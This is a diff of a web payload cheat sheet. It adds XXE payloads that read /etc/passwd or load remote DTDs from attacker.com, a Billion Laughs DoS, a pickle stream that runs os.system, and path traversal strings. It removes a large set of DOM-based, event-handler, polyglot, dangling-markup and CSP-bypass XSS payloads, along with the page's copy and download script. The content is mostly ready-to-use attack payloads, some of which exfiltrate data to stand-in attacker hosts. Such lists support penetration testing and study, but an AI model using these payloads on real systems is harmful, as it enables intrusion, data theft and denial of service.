+{"id":446,"category":"XML External Entity (XXE)","subcategory":"PHP filter base64","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20test%20SYSTEM%20%22php%3a%2f%2ffilter%2fconvert.base64-encode%2fresource%3d%2fetc%2fpasswd%22%3e%5d%3e%3croot%3e%26test%3b%3c%2froot%3e","description":"XXE using php://filter to base64-wrap the read."},
+{"id":447,"category":"XML External Entity (XXE)","subcategory":"OOB parameter entity (encoded)","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20%25%20remote%20SYSTEM%20%22http%3a%2f%2fattacker.com%2fxxe.dtd%22%3e%25remote%3b%5d%3e","description":"Out-of-band XXE loading a remote DTD."},
+{"id":448,"category":"XML External Entity (XXE)","subcategory":"OOB + exfil chain","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20%25%20remote%20SYSTEM%20%22http%3a%2f%2fattacker.com%2fxxe.dtd%22%3e%25remote%3b%25int%3b%25send%3b%5d%3e","description":"OOB XXE with param-entity exfiltration chain."},
+{"id":449,"category":"XML External Entity (XXE)","subcategory":"Error-based OOB","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20%25%20file%20SYSTEM%20%22file%3a%2f%2f%2fetc%2fpasswd%22%3e%3c%21ENTITY%20%25%20eval%20%22%3c%21ENTITY%20%26%23x25%3b%20error%20SYSTEM%20%27file%3a%2f%2f%2fnonexistent%2f%25file%3b%27%3e%22%3e%25eval%3b%25error%3b%5d%3e","description":"Error-based OOB XXE leaking file content via DTD error."},
+{"id":450,"category":"XML External Entity (XXE)","subcategory":"Billion Laughs (encoded)","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20lolz%20%5b%3c%21ENTITY%20lol%20%22lol%22%3e%3c%21ENTITY%20lol2%20%22%26lol%3b%26lol%3b%26lol%3b%26lol%3b%26lol%3b%26lol%3b%26lol%3b%26lol%3b%26lol%3b%26lol%3b%22%3e%3c%21ENTITY%20lol3%20%22%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%26lol2%3b%22%3e%5d%3e%3clolz%3e%26lol3%3b%3c%2flolz%3e","description":"URL-encoded entity-expansion DoS (lab only)."},
 
 /* ============================================================
-   DOM-BASED XSS
+   DESERIALIZATION
    ============================================================ */
-{"id":510,"category":"DOM-Based XSS","subcategory":"hash → innerHTML","payload":"#<img src=x onerror=alert(1)>","description":"Classic source location.hash flowing into innerHTML; server never sees the payload."},
-{"id":511,"category":"DOM-Based XSS","subcategory":"hash → innerHTML - URL-encoded","payload":"%23%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E","description":"URL-encoded hash → innerHTML payload."},
-{"id":512,"category":"DOM-Based XSS","subcategory":"hash → innerHTML - SVG","payload":"#<svg onload=alert(1)>","description":"SVG alternative when img onerror is filtered client-side."},
-{"id":513,"category":"DOM-Based XSS","subcategory":"search → innerHTML","payload":"?q=<svg onload=alert(1)>","description":"Query-string source flowing into innerHTML or document.write."},
-{"id":514,"category":"DOM-Based XSS","subcategory":"search → innerHTML - encoded","payload":"%3Fq%3D%3Csvg%20onload%3Dalert%281%29%3E","description":"URL-encoded search → innerHTML."},
-{"id":515,"category":"DOM-Based XSS","subcategory":"document.write","payload":"#<script>alert(1)<\/script>","description":"document.write(location.hash) executes the injected script."},
-{"id":516,"category":"DOM-Based XSS","subcategory":"document.write - encoded","payload":"%23%3Cscript%3Ealert%281%29%3C%2Fscript%3E","description":"URL-encoded document.write payload."},
-{"id":517,"category":"DOM-Based XSS","subcategory":"eval(hash)","payload":"#alert(1)","description":"eval(location.hash.slice(1)) executes attacker-controlled JavaScript."},
-{"id":518,"category":"DOM-Based XSS","subcategory":"eval(hash) - encoded","payload":"%23alert%281%29","description":"URL-encoded eval(hash) payload."},
-{"id":519,"category":"DOM-Based XSS","subcategory":"location.href - javascript URI","payload":"#javascript:alert(1)","description":"location.href = location.hash without scheme validation allows javascript: URIs."},
-{"id":520,"category":"DOM-Based XSS","subcategory":"location.href - encoded","payload":"%23javascript%3Aalert%281%29","description":"URL-encoded javascript: URI via hash."},
-{"id":521,"category":"DOM-Based XSS","subcategory":"jQuery selector","payload":"#<img src=1 onerror=alert(1)>","description":"$(location.hash) treats the hash as HTML if it starts with '<'; common in hashchange handlers."},
-{"id":522,"category":"DOM-Based XSS","subcategory":"window.name → innerHTML","payload":"<img src=1 onerror=alert(1)>","description":"Set window.name from an opener page, then the target writes it to innerHTML."},
-{"id":523,"category":"DOM-Based XSS","subcategory":"postMessage → innerHTML","payload":"<iframe src=\"https://TARGET/\" onload=\"this.contentWindow.postMessage('<img src=1 onerror=alert(1)>','*')\"></iframe>","description":"Target listens for message events and passes e.data directly to innerHTML."},
-{"id":524,"category":"DOM-Based XSS","subcategory":"postMessage → location.href (javascript:)","payload":"<iframe src=\"https://TARGET/\" onload=\"this.contentWindow.postMessage('javascript:print\\`https://x\\`','*')\"></iframe>","description":"Filter only checks for http/https; javascript: URI with template-literal comment bypasses it."},
-{"id":525,"category":"DOM-Based XSS","subcategory":"postMessage → iframe.src (JSON.parse)","payload":"<iframe src=\"https://TARGET/\" onload='this.contentWindow.postMessage(\"{\\\"type\\\":\\\"load-channel\\\",\\\"url\\\":\\\"javascript:print()\\\"}\",\"*\");'></iframe>","description":"JSON.parse of postMessage data feeds iframe.src; a javascript: URL triggers execution."},
-{"id":526,"category":"DOM-Based XSS","subcategory":"jQuery hashchange → scrollIntoView","payload":"https://TARGET/#<img src=1 onerror=alert(1)>","description":"$(location.hash).scrollIntoView() parses the hash as HTML and executes on hashchange."},
-{"id":527,"category":"DOM-Based XSS","subcategory":"Cookie → href breakout","payload":"?productId=1&evil='><script>print()<\/script>","description":"Page writes location into document.cookie; next load reads the cookie into an href, breaking out with '><script>."},
-{"id":528,"category":"DOM-Based XSS","subcategory":"DOM clobbering - anchor id/name","payload":"<a id=x name=x href=\"javascript:alert(1)\"></a>","description":"Clobber a variable or form element that later code assumes is safe."},
-{"id":529,"category":"DOM-Based XSS","subcategory":"DOM clobbering - form + input","payload":"<form id=x><input name=y value=\"javascript:alert(1)\"></form>","description":"Clobber x.y or document.x.y; useful when a script reads a global without declaring it."},
-{"id":530,"category":"DOM-Based XSS","subcategory":"eval(atob) via hash","payload":"#eval(atob('YWxlcnQoMSk='))","description":"Base64-decoded eval via hash sink to bypass keyword filters."},
-{"id":531,"category":"DOM-Based XSS","subcategory":"document.write - atob","payload":"#<script>eval(atob('YWxlcnQoMSk='))<\/script>","description":"document.write of an atob-eval script."},
-{"id":532,"category":"DOM-Based XSS","subcategory":"innerHTML - data URI img","payload":"#<img src=data:image/svg+xml;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMSk+>","description":"Data-URI SVG executed as an image in innerHTML."},
-{"id":533,"category":"DOM-Based XSS","subcategory":"src → javascript URI","payload":"?next=javascript:alert(1)","description":"Query param that later populates an iframe.src or a.href without scheme validation."},
-{"id":534,"category":"DOM-Based XSS","subcategory":"src → javascript URI - encoded","payload":"%3Fnext%3Djavascript%3Aalert%281%29","description":"URL-encoded javascript: URI in a query param."},
-{"id":535,"category":"DOM-Based XSS","subcategory":"hash → outerHTML","payload":"#<svg onload=alert(1)></svg>","description":"outerHTML assignment from location.hash; use SVGs when img/script are sanitized."},
-{"id":536,"category":"DOM-Based XSS","subcategory":"postMessage - target origin wildcard","payload":"<iframe src=\"https://TARGET/\" onload=\"this.contentWindow.postMessage('<img src=1 onerror=alert(1)>','*')\"></iframe>","description":"Even with '*' target origin, a same-origin listener that skips origin check is exploitable."},
-{"id":537,"category":"DOM-Based XSS","subcategory":"anchor - href + target=_self","payload":"?redirect=javascript:alert(1)","description":"Redirect param that flows into an anchor href; user must click if interaction is needed."},
+{"id":451,"category":"Deserialization","subcategory":"PHP object","payload":"O:4:\"User\":1:{s:4:\"name\";s:4:\"admin\";}","description":"Serialized PHP object; mutate properties to abuse magic methods."},
+{"id":452,"category":"Deserialization","subcategory":"Java stream magic","payload":"AC ED 00 05   (hex)    rO0ABXNy...  (base64)","description":"Java serialized-stream signature markers to recognise/craft gadget chains."},
+{"id":453,"category":"Deserialization","subcategory":"Python pickle","payload":"cos\\nsystem\\n(S'whoami'\\ntR.","description":"Pickle opcode stream invoking os.system on load."},
+{"id":454,"category":"Deserialization","subcategory":".NET ViewState","payload":"/wEPDwUJ...","description":"MAC-less ViewState is a common .NET deserialization sink."},
 
 /* ============================================================
-   EXTENDED XSS - EVENT HANDLERS & TAGS (PortSwigger 2026)
+   PATH TRAVERSAL
    ============================================================ */
-{"id":538,"category":"Cross-Site Scripting (XSS)","subcategory":"onbeforematch (hidden until-found)","payload":"<input type=hidden id=x onbeforematch=alert(1) hidden=until-found>","description":"Fires when a hidden=until-found element is revealed by find-in-page; low interaction."},
-{"id":539,"category":"Cross-Site Scripting (XSS)","subcategory":"onbeforematch - encoded","payload":"%3Cinput%20type%3Dhidden%20id%3Dx%20onbeforematch%3Dalert%281%29%20hidden%3Duntil-found%3E","description":"URL-encoded onbeforematch payload."},
-{"id":540,"category":"Cross-Site Scripting (XSS)","subcategory":"onbeforeprint","payload":"<body onbeforeprint=alert(1)>","description":"Fires before the page is printed."},
-{"id":541,"category":"Cross-Site Scripting (XSS)","subcategory":"onbegin (SVG animate)","payload":"<svg><animate onbegin=alert(1) attributeName=x dur=1s>","description":"SVG animation begin event; no interaction required."},
-{"id":542,"category":"Cross-Site Scripting (XSS)","subcategory":"onbegin - encoded","payload":"%3Csvg%3E%3Canimate%20onbegin%3Dalert%281%29%20attributeName%3Dx%20dur%3D1s%3E","description":"URL-encoded onbegin payload."},
-{"id":543,"category":"Cross-Site Scripting (XSS)","subcategory":"oncontentvisibilityautostatechange","payload":"<xss oncontentvisibilityautostatechange=alert(1) style=display:block;content-visibility:auto>","description":"Fires when content-visibility state changes; works on custom tags and many HTML tags."},
-{"id":544,"category":"Cross-Site Scripting (XSS)","subcategory":"oncontentvisibilityautostatechange (input)","payload":"<input type=hidden oncontentvisibilityautostatechange=alert(1) style=content-visibility:auto>","description":"Hidden-input variant of the content-visibility event."},
-{"id":545,"category":"Cross-Site Scripting (XSS)","subcategory":"onend (SVG animate)","payload":"<svg><animate onend=alert(1) attributeName=x dur=1s>","description":"Fires when an SVG animation ends."},
-{"id":546,"category":"Cross-Site Scripting (XSS)","subcategory":"onfocus + autofocus (custom tag)","payload":"<xss onfocus=alert(1) autofocus tabindex=1>","description":"Custom tag with autofocus and tabindex; fires without user interaction."},
-{"id":547,"category":"Cross-Site Scripting (XSS)","subcategory":"onfocus + autofocus - encoded","payload":"%3Cxss%20onfocus%3Dalert%281%29%20autofocus%20tabindex%3D1%3E","description":"URL-encoded autofocus payload."},
-{"id":548,"category":"Cross-Site Scripting (XSS)","subcategory":"onhashchange","payload":"<body onhashchange=alert(1)><a href=#x>click","description":"Fires when the URL fragment changes."},
-{"id":549,"category":"Cross-Site Scripting (XSS)","subcategory":"onloadedmetadata (audio)","payload":"<audio autoplay onloadedmetadata=alert(1)><source src=validaudio.wav type=audio/wav></audio>","description":"Fires when media metadata loads; some browsers require muted."},
-{"id":550,"category":"Cross-Site Scripting (XSS)","subcategory":"onloadstart (audio)","payload":"<audio onloadstart=alert(1)><source></audio>","description":"Fires when the resource starts loading."},
-{"id":551,"category":"Cross-Site Scripting (XSS)","subcategory":"onpageshow","payload":"<body onpageshow=alert(1)>","description":"Fires when the page is shown, including from bfcache."},
-{"id":552,"category":"Cross-Site Scripting (XSS)","subcategory":"onrepeat (SVG animate)","payload":"<svg><animate onrepeat=alert(1) attributeName=x dur=1s repeatCount=2>","description":"Fires when an SVG animation repeats."},
-{"id":553,"category":"Cross-Site Scripting (XSS)","subcategory":"onscrollend","payload":"<xss onscrollend=alert(1) style=\"display:block;overflow:auto;border:1px dashed;width:500px;height:100px;\"><br><br><br><br><br><br><br><br><br><br><span id=x>test</span></xss>","description":"Fires when scrolling ends; may need programmatic scroll."},
-{"id":554,"category":"Cross-Site Scripting (XSS)","subcategory":"onscrollsnapchange","payload":"<address onscrollsnapchange=alert(1) style=overflow-y:hidden;scroll-snap-type:x><div style=scroll-snap-align:center>1337</div></address>","description":"Fires when scroll snapping changes (limited to specific tags)."},
-{"id":555,"category":"Cross-Site Scripting (XSS)","subcategory":"onsecuritypolicyviolation","payload":"<xss onsecuritypolicyviolation=alert(1)>XSS</xss>","description":"Fires on CSP violations; site-specific but useful when CSP is present."},
-{"id":556,"category":"Cross-Site Scripting (XSS)","subcategory":"onanimationcancel","payload":"<style>@keyframes x{from{left:0;}to{left:1000px;}}:target{animation:10s ease-in-out 0s 1 x;}</style><xss id=x style=\"position:absolute;\" onanimationcancel=alert(1)></xss>","description":"Requires a CSS animation; fires when the animation is cancelled."},
-{"id":557,"category":"Cross-Site Scripting (XSS)","subcategory":"onanimationend","payload":"<style>@keyframes x{}</style><xss style=\"animation-name:x\" onanimationend=alert(1)></xss>","description":"Fires when a CSS animation ends; keyframes can be empty."},
-{"id":558,"category":"Cross-Site Scripting (XSS)","subcategory":"onanimationstart","payload":"<style>@keyframes x{}</style><xss style=\"animation-name:x\" onanimationstart=alert(1)></xss>","description":"Fires immediately when a CSS animation starts."},
-{"id":559,"category":"Cross-Site Scripting (XSS)","subcategory":"oncanplaythrough (video)","payload":"<video oncanplaythrough=alert(1)><source src=\"validvideo.mp4\" type=\"video/mp4\"></video>","description":"Fires when enough data is loaded to play through."},
-{"id":560,"category":"Cross-Site Scripting (XSS)","subcategory":"oncuechange (track)","payload":"<video controls><source src=validvideo.mp4 type=video/mp4><track default oncuechange=alert(1) src=\"data:text/vtt,WEBVTT FILE 1 00:00:00.000 --> 00:00:01.000 X\"></video>","description":"Fires when a subtitle cue changes; requires a valid WebVTT track."},
-{"id":561,"category":"Cross-Site Scripting (XSS)","subcategory":"onfocusin (anchor + tabindex)","payload":"<a id=x tabindex=1 onfocusin=alert(1)></a>","description":"Fires when the element receives focus; tabindex required for non-focusable elements."},
-{"id":562,"category":"Cross-Site Scripting (XSS)","subcategory":"onloadeddata (video)","payload":"<video autoplay onloadeddata=alert(1)><source src=validvideo.mp4 type=video/mp4></video>","description":"Fires when the first frame of media is loaded."},
-{"id":563,"category":"Cross-Site Scripting (XSS)","subcategory":"onplaying (audio)","payload":"<audio autoplay onplaying=alert(1)><source src=validaudio.wav type=audio/wav></audio>","description":"Fires when playback actually starts after buffering."},
-{"id":564,"category":"Cross-Site Scripting (XSS)","subcategory":"onprogress (media)","payload":"<audio controls onprogress=alert(1)><source src=validaudio.mp3 type=audio/mpeg></audio>","description":"Fires periodically while media downloads."},
-{"id":565,"category":"Cross-Site Scripting (XSS)","subcategory":"onratechange (media)","payload":"<video onratechange=alert(1)><source src=validvideo.mp4></video>","description":"Fires when playbackRate changes."},
-{"id":566,"category":"Cross-Site Scripting (XSS)","subcategory":"onseeked (media)","payload":"<video onseeked=alert(1)><source src=validvideo.mp4></video>","description":"Fires when a seek operation completes."},
-{"id":567,"category":"Cross-Site Scripting (XSS)","subcategory":"onseeking (media)","payload":"<video onseeking=alert(1)><source src=validvideo.mp4></video>","description":"Fires when a seek operation begins."},
-{"id":568,"category":"Cross-Site Scripting (XSS)","subcategory":"ontoggle (details open)","payload":"<details open ontoggle=alert(1)>","description":"Fires when the details element opens or closes."},
-{"id":569,"category":"Cross-Site Scripting (XSS)","subcategory":"ontoggle (popover)","payload":"<button popovertarget=x>X</button><div popover id=x ontoggle=alert(1)>","description":"Popover API toggle event; fires when the popover opens or closes."},
-{"id":570,"category":"Cross-Site Scripting (XSS)","subcategory":"ontransitionend","payload":"<style>x{transition:color 1s}</style><xss style=\"color:red\" ontransitionend=alert(1)>X</xss>","description":"Fires when a CSS transition ends; requires a property change to trigger the transition."},
-{"id":571,"category":"Cross-Site Scripting (XSS)","subcategory":"onvolumechange","payload":"<video onvolumechange=alert(1)><source src=validvideo.mp4></video>","description":"Fires when volume or muted state changes."},
-{"id":572,"category":"Cross-Site Scripting (XSS)","subcategory":"onwaiting (media)","payload":"<video onwaiting=alert(1)><source src=validvideo.mp4></video>","description":"Fires when playback stops due to buffering."},
-{"id":573,"category":"Cross-Site Scripting (XSS)","subcategory":"onwheel","payload":"<xss onwheel=alert(1) style=\"display:block;height:100px;width:100px;\">scroll</xss>","description":"Fires on mouse wheel scroll over the element; requires user interaction."},
-{"id":574,"category":"Cross-Site Scripting (XSS)","subcategory":"onbeforeinput","payload":"<input onbeforeinput=alert(1) autofocus>","description":"Fires before an input event on editable elements."},
-{"id":575,"category":"Cross-Site Scripting (XSS)","subcategory":"onbeforetoggle","payload":"<button popovertarget=x>X</button><div popover id=x onbeforetoggle=alert(1)>","description":"Fires before a popover toggles open/closed."},
-{"id":576,"category":"Cross-Site Scripting (XSS)","subcategory":"onscrollend (encoded)","payload":"%3Cxss%20onscrollend%3Dalert%281%29%20style%3D%22display%3Ablock%3Boverflow%3Aauto%3Bheight%3A100px%3B%22%3Escroll%3C%2Fxss%3E","description":"URL-encoded onscrollend payload."},
-{"id":577,"category":"Cross-Site Scripting (XSS)","subcategory":"onfocus - no autofocus","payload":"<xss onfocus=alert(1) tabindex=1>X</xss>","description":"Requires focus (usually by user interaction) but works when autofocus is stripped."},
-
-/* ============================================================
-   POLYGLOT / WAF BYPASS / CSP XSS
-   ============================================================ */
-{"id":578,"category":"Cross-Site Scripting (XSS)","subcategory":"Multi-context polyglot","payload":"javascript:/*--></title></style></textarea><\/script></xmp><svg/onload='+/\\\"/+![]+/'/*\\*/`/'/`</svg>/*","description":"Covers javascript: URI, HTML injection, and SVG onload contexts; useful when injection context is unknown."},
-{"id":579,"category":"Cross-Site Scripting (XSS)","subcategory":"Polyglot - encoded","payload":"javascript%3A%2F%2A--%3E%3C%2Ftitle%3E%3C%2Fstyle%3E%3C%2Ftextarea%3E%3C%2Fscript%3E%3C%2Fxmp%3E%3Csvg%2Fonload%3D%27%2B%2F%5C%22%2F%2B%21%5B%5D%2B%2F%27%2F%2A%5C%2A%2F%60%2F%27%2F%60%3C%2Fsvg%3E%2F%2A","description":"URL-encoded polyglot payload."},
-{"id":580,"category":"Cross-Site Scripting (XSS)","subcategory":"data URI - base64","payload":"data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+","description":"Base64-encoded <svg/onload=alert(2)> in a data: URI."},
-{"id":581,"category":"Cross-Site Scripting (XSS)","subcategory":"data URI - HTML encoded","payload":"data%3Atext%2Fhtml%2C%3Csvg%2Fonload%3Dalert%281%29%3E","description":"URL-encoded data:text/html XSS."},
-{"id":582,"category":"Cross-Site Scripting (XSS)","subcategory":"vbscript (legacy IE)","payload":"vbscript:msgbox(\"XSS\")","description":"Legacy IE-only script protocol; used when javascript: was blocked."},
-{"id":583,"category":"Cross-Site Scripting (XSS)","subcategory":"Hex-escaped javascript scheme","payload":"\\x6A\\x61\\x76\\x61\\x73\\x63\\x72\\x69\\x70\\x74\\x3Aalert(1)","description":"Encodes javascript: as hex escapes; bypasses naive keyword filters."},
-{"id":584,"category":"Cross-Site Scripting (XSS)","subcategory":"Dangling markup - img src","payload":"<img src=\"//evil?","description":"Leaks subsequent markup through the unclosed src attribute to an attacker server."},
-{"id":585,"category":"Cross-Site Scripting (XSS)","subcategory":"Dangling markup - form + textarea","payload":"<form action=//evil><button>XSS</button><textarea name=x>","description":"Captures markup inside the textarea and submits it to the attacker."},
-{"id":586,"category":"Cross-Site Scripting (XSS)","subcategory":"Dangling markup - form target","payload":"<button form=x>XSS</button><form id=x action=//evil target='","description":"Leaks window.name through a form target attribute."},
-{"id":587,"category":"Cross-Site Scripting (XSS)","subcategory":"CSP bypass - base-uri missing","payload":"<base href=\"//evil/\">","description":"If CSP does not restrict base-uri, a base tag can redirect relative script loads to the attacker."},
-{"id":588,"category":"Cross-Site Scripting (XSS)","subcategory":"CSP bypass - JSONP endpoint","payload":"<script src=\"https://trusted.com/jsonp?callback=alert(1)//\"><\/script>","description":"Abuses a whitelisted JSONP endpoint to execute an attacker-controlled callback."},
-{"id":589,"category":"Cross-Site Scripting (XSS)","subcategory":"CSP bypass - JSONP - encoded","payload":"%3Cscript%20src%3D%22https%3A%2F%2Ftrusted.com%2Fjsonp%3Fcallback%3Dalert%281%29%2F%2F%22%3E%3C%2Fscript%3E","description":"URL-encoded JSONP CSP bypass."},
-{"id":590,"category":"Cross-Site Scripting (XSS)","subcategory":"Trusted Types DOM clobbering","payload":"<form id=policy><input name=createHTML value=alert(1)></form>","description":"Clobbers a Trusted Types policy object so a later sink uses attacker-supplied data."},
-{"id":591,"category":"Cross-Site Scripting (XSS)","subcategory":"Dangling markup - meta refresh","payload":"<meta http-equiv=refresh content='0;url=//evil?","description":"Dangling meta refresh content attribute leaks subsequent markup."},
-{"id":592,"category":"Cross-Site Scripting (XSS)","subcategory":"HTML5 hidden bypass","payload":"<input type=hidden oncontentvisibilityautostatechange=alert(1) style=content-visibility:auto>","description":"Hidden input remains interactive for content-visibility events."},
-{"id":593,"category":"Cross-Site Scripting (XSS)","subcategory":"Backtick breakout","payload":"`><script>alert(1)<\/script>","description":"Backtick + > breakout for template-literal / attribute contexts."},
-{"id":594,"category":"Cross-Site Scripting (XSS)","subcategory":"Backtick breakout - encoded","payload":"%60%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E","description":"URL-encoded backtick breakout."},
-{"id":595,"category":"Cross-Site Scripting (XSS)","subcategory":"Dangling markup - HTML comments","payload":"<!--<img src=\"--!>","description":"Mixes <!-- and --!> to break out of HTML comment contexts."},
-{"id":596,"category":"Cross-Site Scripting (XSS)","subcategory":"SVG foreignObject","payload":"<svg><foreignObject><iframe srcdoc=\"<script>alert(1)<\/script>\"></iframe></foreignObject><\/svg>","description":"SVG foreignObject allows embedding HTML/JS; useful when script tags are filtered inside SVG."},
-{"id":597,"category":"Cross-Site Scripting (XSS)","subcategory":"SVG foreignObject - encoded","payload":"%3Csvg%3E%3CforeignObject%3E%3Ciframe%20srcdoc%3D%22%3Cscript%3Ealert%281%29%3C%2Fscript%3E%22%3E%3C%2Fiframe%3E%3C%2FforeignObject%3E%3C%2Fsvg%3E","description":"URL-encoded SVG foreignObject payload."},
-{"id":598,"category":"Cross-Site Scripting (XSS)","subcategory":"MathML mtext + table","payload":"<math><mtext><table><mglyph><style><!--<\/style><img src=x onerror=alert(1)>","description":"MathML/table parser confusion that bypasses some mXSS filters."},
-{"id":599,"category":"Cross-Site Scripting (XSS)","subcategory":"template + document.write","payload":"<template><script>alert(1)<\/script></template>","description":"Template content is inert until cloned; combine with a client-side clone+append gadget."},
-{"id":600,"category":"Cross-Site Scripting (XSS)","subcategory":"noscript mXSS","payload":"<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">","description":"mXSS via noscript parsing differences between server and browser."},
-{"id":601,"category":"Cross-Site Scripting (XSS)","subcategory":"object data - text/html","payload":"<object data=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\"></object>","description":"Embed base64 HTML into an object data URL."},
-{"id":602,"category":"Cross-Site Scripting (XSS)","subcategory":"embed src - text/html","payload":"<embed src=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">","description":"Embed base64 HTML into embed src."},
-{"id":603,"category":"Cross-Site Scripting (XSS)","subcategory":"srcdoc - escaped quotes","payload":"<iframe srcdoc=\"&lt;script&gt;alert(1)&lt;/script&gt;\">","description":"srcdoc with HTML-entity-encoded script content."},
-{"id":604,"category":"Cross-Site Scripting (XSS)","subcategory":"srcdoc - encoded","payload":"%3Ciframe%20srcdoc%3D%22%26lt%3Bscript%26gt%3Balert%281%29%26lt%3B%2Fscript%26gt%3B%22%3E%3C%2Fiframe%3E","description":"URL-encoded srcdoc payload."}
-];
-
-(function () {
-  'use strict';
-
-  const CATEGORY_COLORS = [
-    '#3fb950','#58a6ff','#d29922','#ff7b72','#a371f7',
-    '#79c0ff','#56d364','#e3b341','#f85149','#bc8cff','#39c5cf'
-  ];
-
-  function esc(s) {
-    return String(s)
-      .replace(/&/g, '&amp;')
-      .replace(/</g, '&lt;')
-      .replace(/>/g, '&gt;')
-      .replace(/"/g, '&quot;')
-      .replace(/'/g, '&#39;');
-  }
-
-  function slug(s) {
-    return String(s).toLowerCase().replace(/[^a-z0-9]+/g, '-').replace(/^-+|-+$/g, '');
-  }
-
-  let toastTimer;
-  function toast(msg) {
-    const t = document.getElementById('toast');
-    t.textContent = msg;
-    t.classList.add('show');
-    clearTimeout(toastTimer);
-    toastTimer = setTimeout(() => t.classList.remove('show'), 1600);
-  }
-
-  function copyText(text, btn) {
-    const done = () => {
-      if (btn) {
-        const orig = btn.textContent;
-        btn.textContent = 'Copied!';
-        btn.classList.add('ok');
-        setTimeout(() => { btn.textContent = orig; btn.classList.remove('ok'); }, 1200);
-      }
-      toast('Copied to clipboard');
-    };
-    if (navigator.clipboard && window.isSecureContext) {
-      navigator.clipboard.writeText(text).then(done).catch(() => fallbackCopy(text, done));
-    } else {
-      fallbackCopy(text, done);
-    }
-  }
-
-  function fallbackCopy(text, cb) {
-    const ta = document.createElement('textarea');
-    ta.value = text;
-    ta.style.position = 'fixed';
-    ta.style.opacity = '0';
-    document.body.appendChild(ta);
-    ta.focus(); ta.select();
-    try { document.execCommand('copy'); } catch (e) {}
-    document.body.removeChild(ta);
-    cb();
-  }
-
-  function build() {
-    const categories = [];
-    const seen = new Set();
-    PAYLOADS.forEach(p => {
-      if (!seen.has(p.category)) { seen.add(p.category); categories.push(p.category); }
-    });
-
-    const colorOf = {};
-    categories.forEach((c, i) => { colorOf[c] = CATEGORY_COLORS[i % CATEGORY_COLORS.length]; });
-
-    const navList = document.getElementById('navList');
-    const main = document.getElementById('main');
-
-    let navHTML = '';
-    let mainHTML = '';
-
-    categories.forEach(cat => {
-      const items = PAYLOADS.filter(p => p.category === cat);
-      const color = colorOf[cat];
-      const sid = slug(cat);
-
-      navHTML += `<a href="#cat-${sid}"><span>${esc(cat)}</span><span class="n">${items.length}</span></a>`;
-
-      let cards = '';
-      items.forEach(p => {
-        const searchStr = (p.category + ' ' + p.subcategory + ' ' + p.payload + ' ' + p.description).toLowerCase();
-        cards += `<div class="card" data-search="${esc(searchStr)}">
-          <div class="card-top">
-            <span class="sub">${esc(p.subcategory)}</span>
-            <button class="copy" type="button" data-payload="${esc(p.payload)}">Copy</button>
-          </div>
-          <pre class="code">${esc(p.payload)}</pre>
-          <div class="desc">${esc(p.description)}</div>
-        </div>`;
-      });
-
-      mainHTML += `<section class="cat" id="cat-${sid}" style="--c:${color}">
-        <div class="cat-head">
-          <span class="bar"></span>
-          <h2>${esc(cat)}</h2>
-          <span class="cnt">${items.length} items</span>
-        </div>
-        <div class="cards">${cards}</div>
-      </section>`;
-    });
-
-    navList.innerHTML = navHTML;
-    main.innerHTML = mainHTML;
-
-    document.getElementById('total').textContent = PAYLOADS.length;
-    document.getElementById('shown').textContent = PAYLOADS.length;
-
-    main.addEventListener('click', e => {
-      const btn = e.target.closest('.copy');
-      if (!btn) return;
-      const text = btn.getAttribute('data-payload') || '';
-      copyText(text, btn);
-    });
-  }
-
-  function setupSearch() {
-    const input = document.getElementById('search');
-    const shown = document.getElementById('shown');
-    input.addEventListener('input', () => {
-      const q = input.value.trim().toLowerCase();
-      let count = 0;
-      document.querySelectorAll('.card').forEach(card => {
-        const ok = !q || card.dataset.search.includes(q);
-        card.style.display = ok ? '' : 'none';
-        if (ok) count++;
-      });
-      document.querySelectorAll('section.cat').forEach(sec => {
-        const any = Array.from(sec.querySelectorAll('.card')).some(c => c.style.display !== 'none');
-        sec.style.display = any ? '' : 'none';
-      });
-      shown.textContent = count;
-    });
-  }
-
-  function setupDownload() {
-    document.getElementById('dlBtn').addEventListener('click', () => {
-      const lines = [];
-      document.querySelectorAll('.card').forEach(card => {
-        if (card.style.display === 'none') return;
-        const pre = card.querySelector('pre.code');
-        if (pre) lines.push(pre.textContent);
-      });
-      if (!lines.length) { toast('Nothing visible to download'); return; }
-      const blob = new Blob([lines.join('\n')], { type: 'text/plain;charset=utf-8' });
-      const url = URL.createObjectURL(blob);
-      const a = document.createElement('a');
-      a.href = url;
-      a.download = 'payloads.txt';
-      document.body.appendChild(a);
-      a.click();
-      document.body.removeChild(a);
-      setTimeout(() => URL.revokeObjectURL(url), 1000);
-      toast(`Downloaded ${lines.length} payloads`);
-    });
-  }
-
-  function setupMenu() {
-    const btn = document.getElementById('menuBtn');
-    const side = document.getElementById('sidebar');
-    const scrim = document.getElementById('scrim');
-    btn.addEventListener('click', () => {
-      side.classList.toggle('open');
-      scrim.classList.toggle('show');
-    });
-    scrim.addEventListener('click', () => {
-      side.classList.remove('open');
-      scrim.classList.remove('show');
-    });
-    document.getElementById('navList').addEventListener('click', e => {
-      if (e.target.closest('a') && window.innerWidth <= 820) {
-        side.classList.remove('open');
-        scrim.classList.remove('show');
-      }
-    });
-  }
-
-  document.addEventListener('DOMContentLoaded', () => {
-    build();
-    setupSearch();
-    setupDownload();
-    setupMenu();
-  });
-})();
-</script>
-</body>
-</html>
+{"id":455,"category":"Path Traversal","subcategory":"Deep traversal","payload":"../../../../../../etc/passwd","description":"Over-long traversal to reach filesystem root reliably."},
+{"id":456,"category":"Path Traversal","subcategory":"Windows traversal","payload":"..\\..\\..\\..\\windows\\win.ini","description":"Backslash traversal for Windows targets."},
